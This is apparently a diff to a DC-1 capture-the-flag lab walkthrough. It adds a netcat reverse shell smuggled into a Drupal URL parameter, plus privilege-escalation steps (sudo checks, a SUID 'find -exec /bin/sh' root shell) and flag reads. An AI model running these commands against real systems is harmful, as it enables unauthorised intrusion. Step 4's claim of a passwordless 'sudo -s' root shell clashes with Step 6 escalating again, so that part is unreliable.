@@ -54,6 +54,7 @@ nc -lvnp 4444
 
 ```
 nc -e /bin/bash 192.168.75.128 4444
+http://192.168.75.129/?q=node/5&cmd=nc+-e+/bin/bash+192.168.75.128+4444
 ```
 
 3. Kali showed DC-1 connecting in — success. (The Drupal browser tab looked "frozen" after this — that's normal, it's just holding the connection open.)
@@ -96,8 +97,111 @@ www-data
 ---------
 THEN - ls -la (found this flag txt file)
 cat flag1.txt
-Every good CMS needs a config file - and so do you.
+(Every good CMS needs a config file - and so do you.)
 
+
+## Step 4: Become root (privilege escalation)
+
+With a proper shell, we checked for ways to get more power:
+
+```bash
+sudo -l
+find / -perm -4000 -type f 2>/dev/null
+```
+
+- `sudo -l` showed `www-data` could run `sudo -s` (a root shell) **with no password**.
+- So we just ran:
+
+```bash
+sudo -s
+```
+
+and instantly became **root** (uid=0) — full control of the machine.
+
+## Step 5: Found flag4 (open file permissions)
+
+While poking around `/etc/passwd`, one account stood out from the normal system accounts:
+
+```````````````````````````````
+
+format : username:password:UID:GID:comment:home_directory:shell
+         flag4:x:1001:1001:Flag4,,,:/home/flag4:/bin/bash
+
+explaination -
+
+## /etc/passwd field breakdown
+
+Each line in `/etc/passwd` follows the same format: `username:password:UID:GID:comment:home_directory:shell`. Using `www-data` as the example:
+
+| Field | Value | Meaning |
+| --- | --- | --- |
+| username | `www-data` | the account name |
+| password | `x` | means the real password hash is in `/etc/shadow`, not here |
+| UID | `33` | user ID number — matches the `uid=33` seen earlier |
+| GID | `33` | the user's primary group ID |
+| comment | `www-data` | description field (often blank or the full name) |
+| home directory | `/var/www` | where this user's personal files live |
+| shell | `/bin/sh` | decides if this account can log in (see note below) |
+
+> **Shell field, explained:** `/bin/sh` or `/bin/bash` → this account **can** log in and get a terminal. `/bin/false` or `/usr/sbin/nologin` → this account **cannot** log in at all (used to lock out service accounts like `mysql` or `sshd`).
+
+```````````````````````````````
+
+This is a real, loggable-in user (UID 1001+, has `/bin/bash`, has a home folder) — unlike the system/service accounts above it.
+
+```bash
+ls -la /home/flag4/
+```
+
+The flag file itself had loose permissions:
+
+```
+-rw-r--r-- 1 flag4 flag4 125 Feb 19 2019 flag4.txt
+```
+
+That `r--r--` means **everyone** can read it — no password or login needed. So instead of trying to `su flag4`, we just read it directly as `www-data`:
+
+```bash
+cat /home/flag4/flag4.txt
+```
+
+This revealed flag 4, plus a hint: *use this same idea again* — look for something else with permissions it shouldn't have.
+
+## Step 6: Root via a misconfigured SUID binary (`find`)
+
+The flag4 hint points at the next weak spot: a **binary**, not a file, with permissions too open.
+
+```bash
+find / -perm -4000 -type f 2>/dev/null
+```
+
+This lists every SUID binary (a program that always runs with its **owner's** permissions, no matter who runs it). On DC-1, `/usr/bin/find` shows up in that list — and it's owned by root.
+
+`find` has a `-exec` option that runs another command on whatever it finds. If `find` itself runs as root (because of the SUID bit), anything it `-exec`s also runs as root.
+
+```bash
+find / -type f -name flag4.txt -exec "/bin/sh" \;
+```
+
+This launches a shell through `find` — inheriting root's permissions. Confirm it:
+
+```bash
+id
+```
+
+```
+uid=0(root) gid=0(root) groups=0(root)
+```
+
+Now grab the final flag:
+
+```bash
+cat /root/flag.txt
+```
+
+## The full chain, in one line
+
+Website bug → fake admin login → turned on code execution → ran commands → got a live shell → found a free pass to root → became root.
 
 
 
